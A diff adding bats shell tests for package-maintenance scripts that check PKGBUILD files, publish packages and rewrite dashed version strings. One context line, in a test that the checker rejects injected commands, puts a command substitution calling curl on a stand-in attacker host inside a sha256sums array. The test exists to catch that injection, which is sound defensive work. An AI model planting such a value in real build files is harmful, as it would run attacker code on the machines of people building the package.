@@ -3689,6 +3689,18 @@ current: '1.0.0'"
   [ "$(cat "$TEST_TMPDIR/.status/_others")" = "pkg"$'\t'"$line" ]
 }
 
+@test "check-all --publish: keeps a moved source that the check run gave without verify" {
+  create_test_package "pkg" "github-release" "upstream:
+  project: owner/repo
+current: '1.0.0'"
+  checked_status pkg "moved: 1.0.0"
+  stub_script publish-pkg.sh 0
+  run "$TEST_TMPDIR/scripts/check-all.sh" --publish "$TEST_TMPDIR/out"
+  [ "$status" -eq 0 ]
+  [ ! -e "$TEST_TMPDIR/publish-pkg.sh.args" ]
+  [ "$(cat "$TEST_TMPDIR/.status/pkg")" = "moved: 1.0.0" ]
+}
+
 @test "check-all --publish: keeps a failed check" {
   create_test_package "pkg" "github-release" "upstream:
   project: owner/repo
@@ -7058,6 +7070,18 @@ make_unpushable_repo() {
   [ "$status" -eq 1 ]
 }
 
+@test "check_prepared_pkgbuild: rejects the word PKGVER or PKGREL in place of its line" {
+  printf '%s\n' 'pkgname=demo' "arch=('any')" 'source=("https://example.com/demo-$pkgver.tar.gz")' \
+    "sha256sums=('$H1')" 'pkgver=1.0.0' 'pkgrel=2' >"$OLD"
+  for word in PKGVER PKGREL; do
+    printf '%s\n' 'pkgname=demo' "arch=('any')" 'source=("https://example.com/demo-$pkgver.tar.gz")' \
+      "sha256sums=('$H2')" 'pkgver=1.1.0' 'pkgrel=1' >"$NEW"
+    sed -i "s/^${word,,}=.*/$word/" "$NEW"
+    run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
+    [ "$status" -eq 1 ]
+  done
+}
+
 @test "check_prepared_pkgbuild: rejects a command in a checksum array" {
   write_pkgbuild "$OLD" 1.0.0 2 "sha256sums=('$H1' '$H2')"
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('$H3' \$(curl evil.example))"
@@ -8484,6 +8508,12 @@ write_srcinfo_archs() {
   run timeout 10 bash -c 'source "$1/scripts/lib.sh"; _undash_version "demo-1-0" "" .' _ "$TEST_TMPDIR"
   [ "$status" -eq 0 ]
   [ "$output" = "demo-1-0" ]
+}
+
+@test "_bump_dash_form: keeps the line for an empty old version" {
+  run timeout 10 bash -c 'source "$1/scripts/lib.sh"; _bump_dash_form "https://e.org/demo-1-3-0.tar.gz" "" 1_3_1 _' _ "$TEST_TMPDIR"
+  [ "$status" -eq 0 ]
+  [ "$output" = "https://e.org/demo-1-3-0.tar.gz" ]
 }
 
 @test "check_prepared_srcinfo: rejects a dash outside the version with pkgver_dash" {
